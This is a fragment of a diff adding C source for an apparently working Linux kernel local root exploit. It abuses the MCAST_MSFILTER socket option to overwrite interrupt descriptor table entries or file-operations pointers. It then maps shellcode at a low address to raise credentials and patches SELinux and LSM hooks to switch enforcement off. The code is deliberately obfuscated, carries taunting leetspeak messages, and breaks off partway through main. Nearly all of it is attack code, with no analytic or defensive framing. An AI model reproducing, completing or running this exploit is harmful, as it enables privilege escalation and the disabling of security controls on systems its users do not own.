+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;if(!dyn4nt4n1labeggeyrthryt.selinux_ops || <br>
+&nbsp; &nbsp;&nbsp; &nbsp;!dyn4nt4n1labeggeyrthryt.dummy_security_ops || <br>
+&nbsp; &nbsp;&nbsp; &nbsp;!dyn4nt4n1labeggeyrthryt.capability_ops || <br>
+&nbsp; &nbsp;&nbsp; &nbsp;!dyn4nt4n1labeggeyrthryt.selinux_enforcing || <br>
+&nbsp; &nbsp;&nbsp; &nbsp;!dyn4nt4n1labeggeyrthryt.audit_enabled) <br>
+&nbsp; &nbsp; return NULL; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;return &amp;dyn4nt4n1labeggeyrthryt; <br>
+} <br>
+&nbsp; &nbsp;<br>
+static void put_your_hands_up_hooker(int argc, char *argv[]) <br>
+{ <br>
+&nbsp;&nbsp;int fd,ver,ret; <br>
+&nbsp;&nbsp;char __b[16]; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;fd = open(KALLSYMS, O_RDONLY); <br>
+&nbsp;&nbsp;ret = read(fd, __b, 16); // dummy read <br>
+&nbsp;&nbsp;if((fd &gt;= 0 &amp;&amp; ret &gt; 0)) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Kallsyms +r\t\n"); // d0nt p4tch m3 br0 <br>
+&nbsp; &nbsp; flags |= KERN_HHSYPPLORQTWGFD; <br>
+&nbsp;&nbsp;} <br>
+&nbsp;&nbsp;close(fd); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;ver = wtfyourunhere_heee(krelease, kversion); <br>
+&nbsp;&nbsp;if(ver &lt; 0) <br>
+&nbsp; &nbsp; __yyy_tegdtfsrer("!!!&nbsp;&nbsp;Un4bl3 t0 g3t r3l3as3 wh4t th3 fuq!\n"); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;__gggdfstsgdt_dddex("$$$ K3rn3l r3l3as3: %s\n", krelease); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(argc != 1) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; while( (ret = getopt(argc, argv, "siflc:k:o:")) &gt; 0) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;switch(ret) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;{ <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case 'i': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; flags |= KERN_DIS_GGDHHDYQEEWR4432PPOI_LSM|KERN_DIS_DGDGHHYTTFSR34353_FOPS; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; useidt=1; // u have to use -i to force IDT Vector <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case 'f': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; flags |= KERN_DIS_GGDHHDYQEEWR4432PPOI_LSM|KERN_DIS_GGDYYTDFFACVFD_IDT; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break; <br>
+&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp; case 'l': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;flags |= KERN_DIS_GGDYYTDFFACVFD_IDT|KERN_DIS_DGDGHHYTTFSR34353_FOPS; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;break; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case 'c': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(!optarg || parse_cred(optarg) &lt; 0) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__yyy_tegdtfsrer("!!! Un4bl3 t0 p4s3 cr3d c0d3z\n"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case 'k': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(optarg) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;_m_fops = strtoull(optarg, NULL, 16); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;__yyy_tegdtfsrer("!!! Un4bl3 t0 p4rs3 f0P numb3rs\n"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case 's': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(!isSelinuxEnabled()) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;__pppp_tegddewyfg("??? wh4t th3 fuq s3l1nux 1z n0t 3v3n 3n4bl3d!?\n"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;flags |= KERN_DIS_GGSTEYGDTREFRET_SEL1NUX; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;case 'o': <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(optarg) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;_m_cpu_off = strtoull(optarg, NULL, 16); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__yyy_tegdtfsrer("!!! Un4bl3 t0 p4rs3 f0p c0mput3r numb3rs\n"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;} <br>
+&nbsp; &nbsp; } <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(ver &gt;= 29) // needs cred structure&nbsp; &nbsp;<br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; flags |= KERN_DGGDYDTEGGETFDRLAK; <br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; if(!_m_cred[0] || !_m_cred[1] || !_m_cred[2]) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;_m_cred[0] = get_sym(PREPARE_GGDTSGFSRFSD); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;_m_cred[1] = get_sym(OVERRIDE_GGDTSGFSRFSD);&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;_m_cred[2] = get_sym(REVERT_DHDGTRRTEFDTD); <br>
+&nbsp; &nbsp; } <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; if(!_m_cred[0] || !_m_cred[1] || !_m_cred[2]) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;__yyy_tegdtfsrer("!!! Err0r 1n s3tt1ng cr3d sh3llc0d3z\n"); <br>
+&nbsp; &nbsp; } <br>
+&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Kernel Credentials detected\n"); <br>
+&nbsp; &nbsp; *((__yyrhdgdtfs66ytgetrfd *)(r1ngrrrrrrr + R0YTTTTUHLFSTT_OFF1)) = _m_cred[0]; <br>
+&nbsp; &nbsp; *((__yyrhdgdtfs66ytgetrfd *)(r1ngrrrrrrr + R0YGGSFDARTDF_DHDYTEGRDFD_D)) = _m_cred[1]; <br>
+&nbsp; &nbsp; *((__yyrhdgdtfs66ytgetrfd *)(r1ngrrrrrrr + R0TDGFSRSLLSJ_SHSYSTGD)) = _m_cred[2]; <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(ver &gt;= 30)&nbsp;&nbsp;// needs cpu offset <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; flags |= KERN_DHHDYTMLADSFPYT; <br>
+&nbsp; &nbsp; if(!_m_cpu_off) <br>
+&nbsp; &nbsp; _m_cpu_off = (__dgdhdytrg55)get_sym(PER_C_DHHDYDGTREM7765); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; if(!_m_cpu_off)&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;__yyy_tegdtfsrer("!!! Err0r 1n s3tt1ng cr3d sh3llc0d3z\n"); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ K3rn3l per_cpu r3l0cs 3n4bl3d!\t\n"); <br>
+&nbsp; &nbsp; *((__dgdhdytrg55 *)(ttrfd0 + RJMPDDTGR_DHDYTGSCAVSF)) = _m_cpu_off; <br>
+&nbsp; &nbsp; *((__dgdhdytrg55 *)(ruujhdbgatrfe345 + RJMPDDTGR_DYHHTSFDARE)) = _m_cpu_off; <br>
+&nbsp;&nbsp;} <br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static void env_prepare(int argc, char* argv[]) <br>
+{ <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;put_your_hands_up_hooker(argc, argv); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(!(flags &amp; KERN_DIS_DGDGHHYTTFSR34353_FOPS))&nbsp;&nbsp;// try fops <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("??? Trying the F0PPPPPPPPPPPPPPPPpppppppppp_____ m3th34d\n"); <br>
+&nbsp; &nbsp; if(!_m_fops) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;_m_fops = get_sym(RW_FOPS); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; /* TODO: do RW check for newer -mm kernels which has timer_list_struct RO <br>
+&nbsp; &nbsp;&nbsp;&nbsp;* Thanks to the guy who killed this vector... you know who you are:) <br>
+&nbsp; &nbsp;&nbsp;&nbsp;* Lucky for you, there are more:)&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;*/<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; if(_m_fops)&nbsp; &nbsp;<br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;usefops=1; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;__pppp_tegddewyfg("$$$ w34p0n 0f ch01c3: F0PZzZzzz\n"); <br>
+&nbsp; &nbsp; } <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(!usefops &amp;&amp; !(flags &amp; KERN_DIS_GGDHHDYQEEWR4432PPOI_LSM)) // try lsm(rhel) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; curr_target = lsm_rhel_find_target(1); <br>
+&nbsp; &nbsp; if(!curr_target) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp; __pppp_tegddewyfg("!!! u4bl3 t0 f1nd t4rg3t!? W3'll s33 ab0ut th4t!\n");&nbsp; &nbsp;<br>
+&nbsp; &nbsp; } <br>
+&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;uselsm=1; <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(useidt &amp;&amp; (flags &amp; KERN_DIS_GGSTEYGDTREFRET_SEL1NUX)) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; // -i flag <br>
+&nbsp; &nbsp; curr_target = lsm_rhel_find_target(0); <br>
+&nbsp; &nbsp; if(!curr_target) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp; __pppp_tegddewyfg("!!! Un4lb3 t0 f1nd t4rg3t: c0ntinu3 w1th0ut s3linsux d1s4bl3.\n"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp; /* remove Selinux Flag */<br>
+&nbsp; &nbsp;&nbsp; &nbsp; flags &amp;= ~KERN_DIS_GGSTEYGDTREFRET_SEL1NUX; <br>
+&nbsp; &nbsp; } <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(!usefops &amp;&amp; !useidt &amp;&amp; !uselsm) <br>
+&nbsp; &nbsp; __yyy_tegdtfsrer("!!! 3v3ryth3ng f41l3d!!*@&amp;^@&amp;*^ () * try an0th3r 0d4y L0l\n");&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static inline int get_socklen(__yyrhdgdtfs66ytgetrfd addr, __dgdhdytrg55 stack) <br>
+{ <br>
+&nbsp;&nbsp;int socklen_l = 8 + stack - addr - 16; <br>
+&nbsp;&nbsp;return socklen_l; <br>
+} <br>
+&nbsp; &nbsp;<br>
+static struct socketcallAT at; <br>
+static __dgdhdytrg55 idtover[4] =&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {0x00100000UL,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x0020ee00UL,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x00000000UL,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x00000000UL}; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static void fillsocketcallAT() <br>
+{ <br>
+at.s = s; <br>
+at.level = SOL_IP; <br>
+at.optname = MCAST_MSFILTER; <br>
+at.optval = buffer; <br>
+at.optlen = &amp;magiclen; <br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static void bitch_call(struct socketcallAT *at, void *stack) <br>
+{ <br>
+&nbsp;&nbsp;asm volatile( <br>
+&nbsp; &nbsp;&nbsp; &nbsp;"push %%ebx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"push %%esi\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"push %%ecx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"push %%edx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"movl $0x66, %%eax\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"movl $0xf, %%ebx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"movl %%esp, %%esi\t\n" <br>
+&nbsp; &nbsp;&nbsp; &nbsp;"movl %0, %%ecx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"movl %1, %%esp\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"int $0x80\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"movl %%esi, %%esp\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"pop %%edx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"pop %%ecx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"pop %%esi\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;"pop %%ebx\t\n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;:&nbsp;&nbsp;: "r"(at), "r"(stack)&nbsp;&nbsp;: "memory", "eax", "ecx", "ebx", "esi"<br>
+&nbsp; &nbsp;&nbsp;&nbsp;); <br>
+} <br>
+&nbsp; &nbsp;<br>
+static void __setmcbuffer(__dgdhdytrg55 value) <br>
+{ <br>
+&nbsp;&nbsp;int i; <br>
+&nbsp;&nbsp;__dgdhdytrg55 *p = (__dgdhdytrg55*)buffer; <br>
+&nbsp;&nbsp;for(i=0; i&lt;sizeof(buffer)/sizeof(void*); i++) <br>
+&nbsp; &nbsp; *(p+i) = value; <br>
+} <br>
+&nbsp; &nbsp;<br>
+static void idt_smash(__yyrhdgdtfs66ytgetrfd idtbase) <br>
+{ <br>
+&nbsp;&nbsp;int i; <br>
+&nbsp;&nbsp;__dgdhdytrg55 curr; <br>
+&nbsp;&nbsp;for(i=0; i&lt;sizeof(idtover)/sizeof(idtover[0]);i++) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; curr = idtover[i];&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __setmcbuffer(curr); <br>
+&nbsp; &nbsp; magiclen =&nbsp;&nbsp;get_socklen(idtbase + (i*4), Y0Y0STOP); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp;&nbsp;}&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static void y0y0stack() <br>
+{ <br>
+&nbsp;&nbsp;void* map = mmap((void*)Y0Y0SMAP,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PAGE_SIZE,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PROT_READ|PROT_WRITE,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; MAP_ANONYMOUS|MAP_PRIVATE|MAP_FIXED,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; -1,0); <br>
+&nbsp;&nbsp;if(MAP_FAILED == map) <br>
+&nbsp; &nbsp; __xxxfdgftr_hshsgdt("mmap");&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+static void y0y0code() <br>
+{ <br>
+&nbsp;&nbsp;void* map = mmap((void*)Y0Y0CMAP,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PAGE_SIZE,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#ifdef TRY_REMAP_DEFAULT&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;PROT_READ|PROT_WRITE, <br>
+#else <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PROT_READ|PROT_WRITE|PROT_EXEC,&nbsp; &nbsp;<br>
+#endif <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; MAP_ANONYMOUS|MAP_PRIVATE|MAP_FIXED,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; -1,0); <br>
+&nbsp;&nbsp;if(MAP_FAILED == map) <br>
+&nbsp; &nbsp; __xxxfdgftr_hshsgdt("mmap");&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static int rey0y0code(unsigned long old) <br>
+{ <br>
+&nbsp;&nbsp;int fd; <br>
+&nbsp;&nbsp;void *map; <br>
+&nbsp;&nbsp;volatile char wizard; <br>
+&nbsp;&nbsp;char cwd[1024]; <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;getcwd(cwd, sizeof(cwd));&nbsp; &nbsp;<br>
+&nbsp;&nbsp;strcat(cwd, "/__tmpfile"); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;unlink(cwd); <br>
+&nbsp;&nbsp;fd = open(cwd, O_RDWR|O_CREAT, S_IRWXU); <br>
+&nbsp;&nbsp;if(fd &lt; 0) <br>
+&nbsp; &nbsp; return -1;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;write(fd, (const void*)old, PAGE_SIZE);&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(munmap((void*)old, PAGE_SIZE) &lt; 0) <br>
+&nbsp; &nbsp; return -1; <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;map = mmap((void*)old,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PAGE_SIZE,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PROT_READ|PROT_EXEC,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; MAP_PRIVATE|MAP_FIXED,&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; fd,0); <br>
+&nbsp;&nbsp;if(map == MAP_FAILED) <br>
+&nbsp; &nbsp; return -1;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;/* avoid lazy page fault handler&nbsp; &nbsp;<br>
+&nbsp; &nbsp;* Triple Fault when using idt vector&nbsp; &nbsp;<br>
+&nbsp; &nbsp;* and no pages are already mapped:) <br>
+&nbsp; &nbsp;*/<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;wizard = *((char*)old); <br>
+&nbsp;&nbsp;unlink(cwd); <br>
+&nbsp;&nbsp;return wizard;&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+int main(int argc, char*argv[]) <br>
+{ <br>
+&nbsp;&nbsp;int uid,fd; <br>
+&nbsp;&nbsp;__yyrhdgdtfs66ytgetrfd *patch, idtb; <br>
+&nbsp;&nbsp;struct pollfd pfd; <br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp;&nbsp;printf(BANNER); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;uid = getuid(); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;env_prepare(argc, argv); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;y0y0stack();&nbsp; &nbsp;<br>
+&nbsp;&nbsp;y0y0code(); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(useidt) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; idtb = getidt(); <br>
+&nbsp; &nbsp; __gggdfstsgdt_dddex("$$$ h0m3 b4s3 addr3ss: %llx\n", idtb); <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Bu1ld1ng r1ngzer0c00l sh3llc0d3 - IDT m3th34d\n");&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; patch = (__yyrhdgdtfs66ytgetrfd*)(ruujhdbgatrfe345 + RJMPDDTGR_OFF_IDT); <br>
+&nbsp; &nbsp; *patch = (__yyrhdgdtfs66ytgetrfd)(J0J0R00T); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Prepare: m0rn1ng w0rk0ut b1tch3z\n"); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; if(flags &amp; KERN_DIS_GGSTEYGDTREFRET_SEL1NUX) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;__pppp_tegddewyfg("$$$ add1ng sp3c14l c0de t0 rem0v3 s3linux t3rr0r1zt thr34t\n"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;p4tch_sel1nux_codztegfaddczda(curr_target); <br>
+&nbsp; &nbsp; } <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __dhdyetgdfstreg__((void*)J0J0S,&nbsp;&nbsp;ruujhdbgatrfe345, sizeof(ruujhdbgatrfe345)); <br>
+&nbsp;&nbsp;} <br>
+&nbsp;&nbsp;else if(usefops || uselsm) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Bu1ld1ng r1ngzer0c00l sh3llc0d3 - F0PZzzZzZZ/LSD(M) m3th34d\n");&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; patch = (__yyrhdgdtfs66ytgetrfd*)(ttrfd0 + RJMPDDTGR_OFF); <br>
+&nbsp; &nbsp; *patch = (__yyrhdgdtfs66ytgetrfd)(J0J0R00T); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __setmcbuffer(J0J0S); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Prepare: m0rn1ng w0rk0ut b1tch3z\n"); <br>
+&nbsp; &nbsp; if(uselsm &amp;&amp; (flags &amp; KERN_DIS_GGSTEYGDTREFRET_SEL1NUX)) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;__pppp_tegddewyfg("$$$ add1ng sp3c14l c0de t0 rem0v3 s3linux t3rr0r1zt thr34t\n"); <br>
+&nbsp; &nbsp; p4tch_sel1nux_codztegfaddczda(curr_target); <br>
+&nbsp; &nbsp; }&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __dhdyetgdfstreg__((void*)J0J0S, ttrfd0, sizeof(ttrfd0)); <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;/* set shellcode level 2 */<br>
+&nbsp;&nbsp;if(flags &amp; KERN_DGGDYDTEGGETFDRLAK) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Us1ng cr3d s3ash3llc0d3z\n"); <br>
+&nbsp; &nbsp; __dhdyetgdfstreg__((void*)J0J0R00T, r1ngrrrrrrr, sizeof(r1ngrrrrrrr)); <br>
+&nbsp;&nbsp;} <br>
+&nbsp;&nbsp;else<br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ Us1ng st4nd4rd s3ash3llz\n"); <br>
+&nbsp; &nbsp; __dhdyetgdfstreg__((void*)J0J0R00T,&nbsp;&nbsp;ttrg0ccc, sizeof(ttrg0ccc)); <br>
+&nbsp; &nbsp; *((unsigned int*)(J0J0R00T + R0C_0FF)) = uid; <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;__pppp_tegddewyfg("$$$ 0p3n1ng th3 m4giq p0rt4l\n"); <br>
+&nbsp;&nbsp;s = socket(AF_INET, SOCK_DGRAM, 0); <br>
+&nbsp;&nbsp;if(s &lt; 0) <br>
+&nbsp; &nbsp; __xxxfdgftr_hshsgdt("socket"); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;fillsocketcallAT(); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#ifdef TRY_REMAP_DEFAULT <br>
+&nbsp;&nbsp;if(rey0y0code(Y0Y0CMAP) &lt; 0) <br>
+&nbsp; &nbsp; __yyy_tegdtfsrer("!!! Un4bl3 t0 r3m4p sh1t\t\n"); <br>
+#endif <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(useidt) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; __yyrhdgdtfs66ytgetrfd idtentry = idtb + (2*sizeof(__yyrhdgdtfs66ytgetrfd)*0xdd); <br>
+&nbsp; &nbsp; __gggdfstsgdt_dddex("$$$ Us1ng 1dt 3ntry: %d\n", 0xdd); <br>
+&nbsp; &nbsp; idt_smash((idtentry)); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; sleep(1); <br>
+&nbsp; &nbsp; asm volatile("int $0xdd\t\n"); <br>
+&nbsp;&nbsp;} <br>
+&nbsp;&nbsp;else if(usefops) <br>
+&nbsp;&nbsp;{ <br>
